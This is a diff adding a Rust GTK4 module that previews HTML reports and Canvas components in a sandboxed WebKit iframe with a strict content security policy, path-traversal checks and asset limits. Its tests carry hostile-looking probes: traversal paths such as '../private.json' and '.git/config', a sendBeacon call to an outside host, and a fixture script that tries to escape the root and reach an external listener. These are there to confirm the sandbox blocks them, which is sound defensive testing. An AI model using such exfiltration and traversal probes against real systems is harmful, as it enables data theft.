@@ -1,0 +1,807 @@
+//! Native interactive preview of a verified local report or Canvas component.
+
+mod engine;
+
+use super::{authorized_root, canvas};
+use crate::knowledge_ui::source_browser::catalog::{FileCategory, SourceFile};
+use crate::{
+    knowledge_ui::remote_sources::{verify_route, within},
+    remote_location::RemoteLocation,
+    remote_ssh,
+};
+use gtk4::{self as gtk, gio, glib, prelude::*};
+use jwm_file_core::{
+    Cancellation, FileIdentity, FileKind, IndexChildKey, IndexChildState, observe_index_child,
+    open_indexed_preview,
+};
+use jwm_knowledge::{
+    local_source,
+    store::{Root, SpaceId, Store},
+};
+use std::{
+    cell::{Cell, RefCell},
+    ffi::{CStr, OsStr},
+    fmt::Write as _,
+    io::Read,
+    os::unix::ffi::OsStrExt,
+    path::{Component, Path, PathBuf},
+    rc::Rc,
+    sync::{
+        Arc,
+        atomic::{AtomicUsize, Ordering},
+    },
+    time::Duration,
+};
+
+const REPORT_BYTES: usize = 16 * 1024 * 1024;
+const ASSET_BYTES: usize = 8 * 1024 * 1024;
+const ASSET_REQUESTS: usize = 48;
+const ASSET_TOTAL: usize = 64 * 1024 * 1024;
+const ASSET_BASE: &str = "jwm-report://assets/";
+const REPORT_CSP: &str = "default-src 'none'; script-src 'unsafe-inline' 'unsafe-eval' jwm-report:; style-src 'unsafe-inline' jwm-report:; img-src data: blob: jwm-report:; font-src data: jwm-report:; media-src data: blob: jwm-report:; connect-src jwm-report:; base-uri jwm-report:; form-action 'none'; object-src 'none'; worker-src 'none'; frame-src 'none'";
+
+#[derive(Clone)]
+pub(in crate::knowledge_ui) struct Source {
+    target: Target,
+    html: bool,
+}
+
+#[derive(Clone)]
+enum Target {
+    Local {
+        space: SpaceId,
+        file: SourceFile,
+    },
+    Remote {
+        root: RemoteLocation,
+        file: RemoteLocation,
+    },
+}
+
+impl Source {
+    pub(super) fn from_file(space: SpaceId, file: &SourceFile) -> Option<Self> {
+        let html = file.category == FileCategory::Html;
+        (html || file.category == FileCategory::Canvas).then(|| Self {
+            target: Target::Local {
+                space,
+                file: file.clone(),
+            },
+            html,
+        })
+    }
+
+    pub(in crate::knowledge_ui) fn from_remote(
+        root: RemoteLocation,
+        file: RemoteLocation,
+    ) -> Option<Self> {
+        if !within(&root, &file) {
+            return None;
+        }
+        let RemoteLocation::Sftp { path, .. } = &file else {
+            return None;
+        };
+        let extension = path.extension()?.to_str()?.to_ascii_lowercase();
+        let html = matches!(extension.as_str(), "htm" | "html");
+        (html || matches!(extension.as_str(), "tsx" | "jsx")).then_some(Self {
+            target: Target::Remote { root, file },
+            html,
+        })
+    }
+}
+
+enum Scope {
+    Local { space: SpaceId, root: Root },
+    Remote(RemoteLocation),
+}
+
+struct Prepared {
+    html: String,
+    assets: Scope,
+}
+
+pub(super) struct Resources {
+    scope: Arc<Scope>,
+    requests: Cell<usize>,
+    read_bytes: Arc<AtomicUsize>,
+    cancel: PreviewCancel,
+}
+
+pub(super) struct Asset {
+    scope: Arc<Scope>,
+    path: PathBuf,
+    content_type: &'static CStr,
+    read_bytes: Arc<AtomicUsize>,
+    cancel: PreviewCancel,
+}
+
+#[derive(Clone, Default)]
+struct PreviewCancel {
+    local: Cancellation,
+    remote: gio::Cancellable,
+}
+
+impl PreviewCancel {
+    fn cancel(&self) {
+        self.local.cancel();
+        self.remote.cancel();
+    }
+}
+
+impl Resources {
+    fn new(scope: Scope) -> Rc<Self> {
+        Rc::new(Self {
+            scope: Arc::new(scope),
+            requests: Cell::new(0),
+            read_bytes: Arc::new(AtomicUsize::new(0)),
+            cancel: PreviewCancel::default(),
+        })
+    }
+
+    fn cancel(&self) {
+        self.cancel.cancel();
+    }
+
+    fn obtain(&self, uri: &str) -> Option<Asset> {
+        if self.requests.get() >= ASSET_REQUESTS
+            || self.read_bytes.load(Ordering::Relaxed) >= ASSET_TOTAL
+            || self.cancel.local.check().is_err()
+        {
+            return None;
+        }
+        let path = asset_path(uri)?;
+        let content_type = content_type(&path)?;
+        self.requests.set(self.requests.get() + 1);
+        Some(Asset {
+            scope: self.scope.clone(),
+            path,
+            content_type,
+            read_bytes: self.read_bytes.clone(),
+            cancel: self.cancel.clone(),
+        })
+    }
+}
+
+fn asset_path(uri: &str) -> Option<PathBuf> {
+    let path = uri.strip_prefix(ASSET_BASE)?.split(['?', '#']).next()?;
+    if path.is_empty() || path.len() > 4096 {
+        return None;
+    }
+    let mut result = PathBuf::new();
+    for component in path.split('/') {
+        let bytes = glib::Uri::unescape_bytes(component, Some("/\\")).ok()?;
+        if bytes.is_empty() || bytes[0] == b'.' || bytes.contains(&0) {
+            return None;
+        }
+        result.push(OsStr::from_bytes(&bytes));
+    }
+    result
+        .components()
+        .all(|component| matches!(component, Component::Normal(_)))
+        .then_some(result)
+}
+
+fn content_type(path: &Path) -> Option<&'static CStr> {
+    match path.extension()?.to_str()?.to_ascii_lowercase().as_str() {
+        "js" | "mjs" => Some(c"text/javascript"),
+        "css" => Some(c"text/css"),
+        "csv" => Some(c"text/csv"),
+        "tsv" => Some(c"text/tab-separated-values"),
+        "json" => Some(c"application/json"),
+        "png" => Some(c"image/png"),
+        "jpg" | "jpeg" => Some(c"image/jpeg"),
+        "webp" => Some(c"image/webp"),
+        "gif" => Some(c"image/gif"),
+        "svg" => Some(c"image/svg+xml"),
+        "woff2" => Some(c"font/woff2"),
+        "woff" => Some(c"font/woff"),
+        "mp4" => Some(c"video/mp4"),
+        "webm" => Some(c"video/webm"),
+        "wav" => Some(c"audio/wav"),
+        "mp3" => Some(c"audio/mpeg"),
+        _ => None,
+    }
+}
+
+impl Asset {
+    async fn read(self) -> Option<(Vec<u8>, &'static CStr)> {
+        let content_type = self.content_type;
+        let data = match self.scope.as_ref() {
+            Scope::Local { root, .. } => {
+                let local_path = root.path.join(&self.path);
+                let _hold = crate::device_release::hold_transfer(&[&local_path]).ok()?;
+                gio::spawn_blocking(move || self.read_local())
+                    .await
+                    .ok()??
+            }
+            Scope::Remote(root) => self.read_remote(root).await?,
+        };
+        Some((data, content_type))
+    }
+
+    fn read_local(&self) -> Option<Vec<u8>> {
+        let Scope::Local { space, root } = self.scope.as_ref() else {
+            return None;
+        };
+        let cancel = &self.cancel.local;
+        cancel.check().ok()?;
+        let store = Store::from_environment().ok()?;
+        let authorized = || {
+            store
+                .roots(*space)
+                .ok()
+                .is_some_and(|roots| roots.contains(root))
+                && local_source::root_identity(&root.path)
+                    .ok()
+                    .is_some_and(|identity| identity.key_bytes().as_slice() == root.identity)
+        };
+        if !authorized() {
+            return None;
+        }
+        let relative = &self.path;
+        let parent = relative.parent()?;
+        let absolute_parent = if parent.as_os_str().is_empty() {
+            root.path.clone()
+        } else {
+            root.path.join(parent)
+        };
+        let directory = local_source::root_identity(&absolute_parent).ok()?;
+        let key = IndexChildKey {
+            directory: parent.to_path_buf(),
+            directory_identity: FileIdentity {
+                device: directory.device,
+                inode: directory.inode,
+            },
+            name: relative.file_name()?.to_owned(),
+        };
+        let witness = local_source::root_identity(&root.path).ok()?;
+        if witness.key_bytes().as_slice() != root.identity {
+            return None;
+        }
+        let root_identity = FileIdentity {
+            device: witness.device,
+            inode: witness.inode,
+        };
+        let IndexChildState::Present {
+            kind: FileKind::Regular,
+            identity,
+        } = observe_index_child(&root.path, root_identity, &key, cancel).ok()?
+        else {
+            return None;
+        };
+        let asset = open_indexed_preview(
+            &root.path,
+            root_identity,
+            relative,
+            key.directory_identity,
+            identity,
+            cancel,
+        )
+        .ok()?;
+        let size = usize::try_from(asset.version().byte_len()).ok()?;
+        if size > ASSET_BYTES {
+            return None;
+        }
+        // Reserve total bytes before allocation, including concurrent requests.
+        self.read_bytes
+            .fetch_update(Ordering::Relaxed, Ordering::Relaxed, |used| {
+                used.checked_add(size).filter(|&sum| sum <= ASSET_TOTAL)
+            })
+            .ok()?;
+        let mut data = Vec::new();
+        asset
+            .clone_input()
+            .ok()?
+            .take(size as u64 + 1)
+            .read_to_end(&mut data)
+            .ok()?;
+        if data.len() != size || !authorized() {
+            return None;
+        }
+        asset.verify(cancel).ok()?;
+        let IndexChildState::Present {
+            kind: FileKind::Regular,
+            identity: current,
+        } = observe_index_child(&root.path, root_identity, &key, cancel).ok()?
+        else {
+            return None;
+        };
+        (current == identity).then_some(data)
+    }
+
+    async fn read_remote(&self, root: &RemoteLocation) -> Option<Vec<u8>> {
+        let mut location = root.clone();
+        for part in self.path.components() {
+            let Component::Normal(name) = part else {
+                return None;
+            };
+            location = location.child(name)?;
+        }
+        if !within(root, &location) {
+            return None;
+        }
+        self.read_bytes
+            .fetch_update(Ordering::Relaxed, Ordering::Relaxed, |used| {
+                used.checked_add(ASSET_BYTES)
+                    .filter(|&sum| sum <= ASSET_TOTAL)
+            })
+            .ok()?;
+        let result = read_remote(&location, ASSET_BYTES, &self.cancel.remote)
+            .await
+            .ok();
+        self.read_bytes.fetch_sub(
+            ASSET_BYTES - result.as_ref().map_or(0, Vec::len),
+            Ordering::Relaxed,
+        );
+        result
+    }
+}
+
+fn asset_base(path: &Path) -> String {
+    let mut base = ASSET_BASE.to_owned();
+    for &byte in path.as_os_str().as_bytes() {
+        if byte.is_ascii_alphanumeric() || b"/-._~".contains(&byte) {
+            base.push(char::from(byte));
+        } else {
+            let _ = write!(base, "%{byte:02X}");
+        }
+    }
+    if !base.ends_with('/') {
+        base.push('/');
+    }
+    base
+}
+
+fn report_document(source: &str, base: &str) -> String {
+    let inner = format!(
+        "<!doctype html><meta charset=\"utf-8\"><meta http-equiv=\"Content-Security-Policy\" content=\"{REPORT_CSP}\"><base href=\"{base}\">{source}"
+    );
+    let escaped = glib::markup_escape_text(&inner);
+    format!(
+        "<!doctype html><meta charset=\"utf-8\"><style>html,body,iframe{{margin:0;width:100%;height:100%;border:0;display:block}}</style><iframe title=\"交互式报告\" sandbox=\"allow-scripts\" srcdoc=\"{escaped}\"></iframe>"
+    )
+}
+
+fn limit(html: bool) -> usize {
+    if html {
+        REPORT_BYTES
+    } else {
+        canvas::MAX_SOURCE_BYTES
+    }
+}
+
+fn build(source: &str, file: &Path, html: bool, assets: Scope) -> Result<Prepared, String> {
+    let base = asset_base(file.parent().unwrap_or_else(|| Path::new("")));
+    let html = if html {
+        report_document(source, &base)
+    } else {
+        let path = jwm_file_core::display_native_name(file.file_name().unwrap_or(file.as_os_str()));
+        canvas::document_with_assets(source, &path, &base)?
+    };
+    Ok(Prepared { html, assets })
+}
+
+fn prepare_local(
+    space: SpaceId,
+    file: &SourceFile,
+    html: bool,
+    cancel: &Cancellation,
+) -> Result<Prepared, String> {
+    let store = Store::from_environment().map_err(|error| error.to_string())?;
+    let root = authorized_root(&store, space, file, cancel)?;
+    let witness = local_source::root_identity(&root.path).map_err(|error| error.to_string())?;
+    if witness.key_bytes().as_slice() != root.identity {
+        return Err("报告来源已更改。".into());
+    }
+    let text = local_source::read_selected_text(
+        &root.path,
+        witness,
+        &file.relative,
+        file.identity,
+        limit(html),
+        cancel,
+    )
+    .map_err(|error| error.to_string())?;
+    if authorized_root(&store, space, file, cancel)? != root {
+        return Err("报告来源已更改。".into());
+    }
+    build(
+        &text.text,
+        &file.relative,
+        html,
+        Scope::Local { space, root },
+    )
+}
+
+async fn read_remote(
+    file: &RemoteLocation,
+    limit: usize,
+    cancel: &gio::Cancellable,
+) -> Result<Vec<u8>, String> {
+    let parent = file.parent().ok_or("报告地址无效。")?;
+    let result = glib::future_with_timeout(Duration::from_secs(40), async {
+        verify_route(&parent, cancel).await?;
+        let bytes = remote_ssh::read_document(&file.uri(), limit, cancel).await?;
+        verify_route(&parent, cancel).await?;
+        Ok(bytes)
+    })
+    .await;
+    result.map_err(|_| "读取远程报告或资源超时。".to_owned())?
+}
+
+async fn prepare(source: Source, cancel: PreviewCancel) -> Result<Prepared, String> {
+    let html = source.html;
+    match source.target {
+        Target::Local { space, file } => {
+            let _hold = crate::device_release::hold_transfer(&[&file.full])?;
+            gio::spawn_blocking(move || prepare_local(space, &file, html, &cancel.local))
+                .await
+                .map_err(|_| "无法读取交互预览。".to_owned())?
+        }
+        Target::Remote { root, file } => {
+            let bytes = read_remote(&file, limit(html), &cancel.remote).await?;
+            let (
+                RemoteLocation::Sftp { path, .. },
+                RemoteLocation::Sftp {
+                    path: root_path, ..
+                },
+            ) = (&file, &root)
+            else {
+                return Err("远程报告来源无效。".into());
+            };
+            let relative = path
+                .strip_prefix(root_path)
+                .map_err(|_| "远程报告不在所选来源内。")?
+                .to_path_buf();
+            let text = String::from_utf8(bytes).map_err(|_| "交互报告需要 UTF-8 编码。")?;
+            gio::spawn_blocking(move || build(&text, &relative, html, Scope::Remote(root)))
+                .await
+                .map_err(|_| "无法读取交互预览。".to_owned())?
+        }
+    }
+}
+
+pub(in crate::knowledge_ui) struct Pane {
+    button: gtk::ToggleButton,
+    page: gtk::Box,
+    status: gtk::Label,
+    source: RefCell<Option<Source>>,
+    presentation: RefCell<Option<(engine::Engine, Rc<Resources>)>>,
+    epoch: Cell<u64>,
+    cancel: RefCell<Option<PreviewCancel>>,
+}
+
+impl Pane {
+    pub(in crate::knowledge_ui) fn new(stack: &gtk::Stack) -> Rc<Self> {
+        let button = gtk::ToggleButton::with_label("交互预览");
+        button.set_widget_name("jwm-knowledge-interactive-toggle");
+        button.set_tooltip_text(Some("在隔离的 WebKit 窗格中打开 HTML 报告或 Canvas"));
+        button.set_halign(gtk::Align::Start);
+        button.set_visible(false);
+        let page = gtk::Box::new(gtk::Orientation::Vertical, 0);
+        page.set_vexpand(true);
+        let status = gtk::Label::builder()
+            .wrap(true)
+            .selectable(true)
+            .xalign(0.0)
+            .build();
+        status.set_widget_name("jwm-knowledge-interactive-status");
+        page.append(&status);
+        let pane = Rc::new(Self {
+            button,
+            page,
+            status,
+            source: RefCell::default(),
+            presentation: RefCell::default(),
+            epoch: Cell::default(),
+            cancel: RefCell::default(),
+        });
+        let weak_pane = Rc::downgrade(&pane);
+        let weak_stack = stack.downgrade();
+        pane.button.connect_toggled(move |button| {
+            let (Some(pane), Some(stack)) = (weak_pane.upgrade(), weak_stack.upgrade()) else {
+                return;
+            };
+            if button.is_active() {
+                let Some(source) = pane.source.borrow().clone() else {
+                    return;
+                };
+                button.set_label("返回正文与源码");
+                stack.set_visible_child_name("interactive");
+                pane.run(source);
+            } else {
+                pane.stop();
+                button.set_label("交互预览");
+                if stack.visible_child_name().as_deref() == Some("interactive") {
+                    stack.set_visible_child_name("text");
+                }
+            }
+        });
+        pane
+    }
+
+    pub(in crate::knowledge_ui) fn widget(&self) -> &gtk::Box {
+        &self.page
+    }
+    pub(in crate::knowledge_ui) fn button(&self) -> &gtk::ToggleButton {
+        &self.button
+    }
+
+    pub(in crate::knowledge_ui) fn set_source(&self, source: Option<Source>) {
+        self.stop();
+        self.button.set_active(false);
+        self.button.set_visible(source.is_some());
+        self.source.replace(source);
+    }
+
+    fn stop(&self) {
+        if let Some(cancel) = self.cancel.take() {
+            cancel.cancel();
+        }
+        self.epoch.set(self.epoch.get().wrapping_add(1));
+        if let Some((engine, resources)) = self.presentation.take() {
+            resources.cancel();
+            self.page.remove(engine.widget());
+        }
+    }
+
+    fn run(self: &Rc<Self>, source: Source) {
+        self.stop();
+        self.status.set_visible(true);
+        self.status.set_text("正在读取并验证交互报告…");
+        let cancel = PreviewCancel::default();
+        self.cancel.replace(Some(cancel.clone()));
+        let epoch = self.epoch.get();
+        let weak = Rc::downgrade(self);
+        glib::spawn_future_local(async move {
+            let result = prepare(source, cancel).await;
+            let Some(pane) = weak.upgrade().filter(|pane| pane.epoch.get() == epoch) else {
+                return;
+            };
+            pane.cancel.take();
+            match result {
+                Ok(work) => {
+                    let resources = Resources::new(work.assets);
+                    match engine::Engine::new(&work.html, resources.clone()) {
+                        Ok(engine) => {
+                            pane.status.set_visible(false);
+                            pane.page.append(engine.widget());
+                            pane.presentation.replace(Some((engine, resources)));
+                        }
+                        Err(error) => pane.status.set_text(&error),
+                    }
+                }
+                Err(error) => pane.status.set_text(&error),
+            }
+        });
+    }
+}
+
+impl Drop for Pane {
+    fn drop(&mut self) {
+        self.stop();
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use std::{fs, net::TcpListener, time::Duration};
+
+    #[test]
+    fn report_assets_are_relative_and_typed() {
+        let path = asset_path("jwm-report://assets/img/curve%20one.png?v=1").unwrap();
+        assert_eq!(path, Path::new("img/curve one.png"));
+        assert_eq!(content_type(&path), Some(c"image/png"));
+        for path in [
+            "../private.json",
+            "%2e%2e/private.json",
+            ".git/config",
+            "sub%2Fother.js",
+            "sub/%00.js",
+            "sub%5Cother.js",
+        ] {
+            assert!(
+                asset_path(&format!("{ASSET_BASE}{path}")).is_none(),
+                "{path}"
+            );
+        }
+        assert!(asset_path("https://external.invalid/assets/visual.js").is_none());
+        assert!(content_type(Path::new("private.key")).is_none());
+        assert!(content_type(Path::new("untrusted.html")).is_none());
+    }
+
+    #[test]
+    fn wrapper_has_only_an_opaque_script_frame() {
+        let page = report_document(
+            r#"<script>navigator.sendBeacon('https://outside.invalid','a')</script><button id="go">Run</button>"#,
+            &asset_base(Path::new("测/plots")),
+        );
+        assert!(page.contains("sandbox=\"allow-scripts\""));
+        assert!(page.contains("connect-src jwm-report:"));
+        assert!(page.contains("jwm-report://assets/%E6%B5%8B/plots/"));
+        assert!(page.contains("&lt;script&gt;"));
+        assert!(!page.contains("<script>"));
+        assert!(!page.contains("allow-same-origin"));
+    }
+
+    #[test]
+    #[ignore = "requires an isolated GTK display, XDG profile, and WebKitGTK 6"]
+    fn native_webkit_report_runs_interactions_and_only_reads_verified_assets() {
+        gtk::init().unwrap();
+        let data = PathBuf::from(std::env::var_os("XDG_DATA_HOME").expect("isolated XDG data"));
+        assert!(data.starts_with(std::env::temp_dir()));
+        let root_path = data.join("report-fixture");
+        fs::create_dir_all(root_path.join("project/img")).unwrap();
+        fs::write(root_path.join("project/data.json"), "{\"value\":42}").unwrap();
+        fs::write(root_path.join("outside.json"), "{\"value\":99}").unwrap();
+        fs::write(data.join("escape.json"), "{\"value\":77}").unwrap();
+        std::os::unix::fs::symlink("../outside.json", root_path.join("project/link.json")).unwrap();
+        let external = TcpListener::bind("127.0.0.1:0").unwrap();
+        external.set_nonblocking(true).unwrap();
+        let script = r#"
+          <button id="update">Read</button><output id="value">empty</output>
+          <script>
+            async function read(path) {
+              try { const response = await fetch(path); return response.ok ? (await response.json()).value : 'denied'; }
+              catch (_) { return 'denied'; }
+            }
+            document.querySelector('button').onclick = async () => {
+              let host = 'accessible';
+              try { parent.document.body.dataset.shared = 'yes'; } catch (_) { host = 'opaque'; }
+              const data = await read('data.json');
+              const link = await read('link.json');
+              const above = await read('../outside.json');
+              const escape = await read('../../escape.json');
+              const external = await read('EXTERNAL');
+              document.querySelector('output').textContent = data;
+              parent.postMessage([data, link, above, escape, external, host].join('|'), '*');
+            };
+            window.addEventListener('message', event => {
+              if (event.source === parent && event.data === 'click') document.querySelector('button').click();
+            });
+          </script>"#
+            .replace("EXTERNAL", &format!("http://{}/probe", external.local_addr().unwrap()));
+        let mut store = Store::from_environment().unwrap();
+        let space = store.create_space("Report test").unwrap();
+        let identity = local_source::root_identity(&root_path).unwrap();
+        store
+            .allow_root(space, &root_path, &identity.key_bytes())
+            .unwrap();
+        let resources = Resources::new(Scope::Local {
+            space,
+            root: store.roots(space).unwrap().remove(0),
+        });
+        let engine = engine::Engine::new(
+            &report_document(&script, &asset_base(Path::new("project"))),
+            resources,
+        )
+        .unwrap();
+        let window = gtk::Window::builder()
+            .default_width(640)
+            .default_height(480)
+            .child(engine.widget())
+            .build();
+        window.present();
+        glib::MainContext::default().block_on(async {
+            glib::future_with_timeout(Duration::from_secs(20), async {
+                while engine.evaluate("!!document.querySelector('iframe') && document.readyState === 'complete'").await.unwrap() != "true" {
+                    glib::timeout_future(Duration::from_millis(25)).await;
+                }
+                engine.evaluate("window.addEventListener('message', e => window.testResult = e.data); document.querySelector('iframe').contentWindow.postMessage('click', '*'); 0").await.unwrap();
+                loop {
+                    let result = engine.evaluate("window.testResult || ''").await.unwrap();
+                    if !result.is_empty() {
+                        assert_eq!(result, "42|denied|99|denied|denied|opaque");
+                        break;
+                    }
+                    glib::timeout_future(Duration::from_millis(25)).await;
+                }
+            }).await.expect("interactive WebKit report did not complete");
+        });
+        assert!(
+            matches!(external.accept(), Err(error) if error.kind() == std::io::ErrorKind::WouldBlock)
+        );
+        window.close();
+    }
+
+    #[test]
+    #[ignore = "requires isolated GTK and WebKitGTK 6"]
+    fn native_webkit_canvas_updates_button_state_in_opaque_frame() {
+        gtk::init().unwrap();
+        let source = r#"
+            import { Button, H1, Stack } from 'cursor/canvas';
+            import { useEffect, useState } from 'react';
+            export default function Counter() {
+                const [value, setValue] = useState(0);
+                useEffect(() => {
+                    const onMessage = e => {
+                        if (e.source === parent && e.data === 'click') document.querySelector('button').click();
+                    };
+                    window.addEventListener('message', onMessage);
+                    return () => window.removeEventListener('message', onMessage);
+                }, []);
+                useEffect(() => {
+                    let boundary = 'accessible';
+                    try { parent.document.body.dataset.changed = 'yes'; } catch (_) { boundary = 'opaque'; }
+                    parent.postMessage('canvas:' + value + ':' + boundary, '*');
+                }, [value]);
+                return <Stack><H1>Test Canvas</H1><Button onClick={() => setValue(value + 1)}>Increase</Button></Stack>;
+            }
+        "#;
+        let html = canvas::document_with_assets(source, "counter.canvas.tsx", ASSET_BASE).unwrap();
+        // Test-only outer listener records the controlled fixture's message.
+        let html = html.replace("<body>", "<body><script>window.addEventListener('message', e=>{if(typeof e.data==='string' && e.data.startsWith('canvas:')) window.counter=e.data;});</script>");
+        let engine = engine::Engine::new(
+            &html,
+            Resources::new(Scope::Remote(
+                RemoteLocation::parse("sftp://invalid.example/source")
+                    .unwrap()
+                    .unwrap(),
+            )),
+        )
+        .unwrap();
+        let window = gtk::Window::builder()
+            .default_width(640)
+            .default_height(480)
+            .child(engine.widget())
+            .build();
+        window.present();
+        glib::MainContext::default().block_on(async {
+            glib::future_with_timeout(Duration::from_secs(20), async {
+                while engine.evaluate("window.counter || ''").await.unwrap() != "canvas:0:opaque" {
+                    glib::timeout_future(Duration::from_millis(25)).await;
+                }
+                engine.evaluate("document.querySelector('iframe').contentWindow.postMessage('click', '*'); 0").await.unwrap();
+                while engine.evaluate("window.counter || ''").await.unwrap() != "canvas:1:opaque" {
+                    glib::timeout_future(Duration::from_millis(25)).await;
+                }
+            }).await.expect("Canvas button did not update inside native WebKit");
+        });
+        window.close();
+    }
+
+    #[test]
+    #[ignore = "requires WebKitGTK, private loopback SFTP and an isolated native display"]
+    fn native_sftp_webkit_reads_verified_html_and_relative_json() {
+        gtk::init().unwrap();
+        let uri = std::env::var("JWM_KNOWLEDGE_SFTP_FIXTURE").expect("private SFTP fixture");
+        let root = RemoteLocation::parse(&uri).unwrap().unwrap();
+        assert!(
+            matches!(&root, RemoteLocation::Sftp { server, .. } if server.rsplit('@').next().is_some_and(|server| server.starts_with("127.0.0.1:")))
+        );
+        let app = gtk::Application::builder()
+            .application_id("org.jwm.Files.InteractiveSftpAcceptance")
+            .flags(gio::ApplicationFlags::NON_UNIQUE)
+            .build();
+        app.register(gio::Cancellable::NONE).unwrap();
+        let window = gtk::ApplicationWindow::builder()
+            .application(&app)
+            .default_width(640)
+            .default_height(480)
+            .build();
+        window.present();
+        glib::MainContext::default().block_on(async {
+            glib::future_with_timeout(Duration::from_secs(25), async {
+                let cancel = gio::Cancellable::new();
+                remote_ssh::list(&root.uri(), &window, &cancel).await.unwrap();
+                let file = root.child(OsStr::new("interactive.html")).unwrap();
+                let prepared = prepare(Source::from_remote(root, file).unwrap(), PreviewCancel::default()).await.unwrap();
+                let engine = engine::Engine::new(&prepared.html, Resources::new(prepared.assets)).unwrap();
+                window.set_child(Some(engine.widget()));
+                while engine.evaluate("!!document.querySelector('iframe') && document.readyState === 'complete'").await.unwrap() != "true" {
+                    glib::timeout_future(Duration::from_millis(25)).await;
+                }
+                engine.evaluate("window.addEventListener('message', e=>window.remoteResult=e.data); document.querySelector('iframe').contentWindow.postMessage('read','*'); 0").await.unwrap();
+                loop {
+                    let result = engine.evaluate("window.remoteResult || ''").await.unwrap();
+                    if !result.is_empty() {
+                        assert_eq!(result, "sftp:73");
+                        break;
+                    }
+                    glib::timeout_future(Duration::from_millis(25)).await;
+                }
+            }).await.expect("remote HTML and JSON did not render inside WebKit");
+        });
+        window.close();
+    }
+}
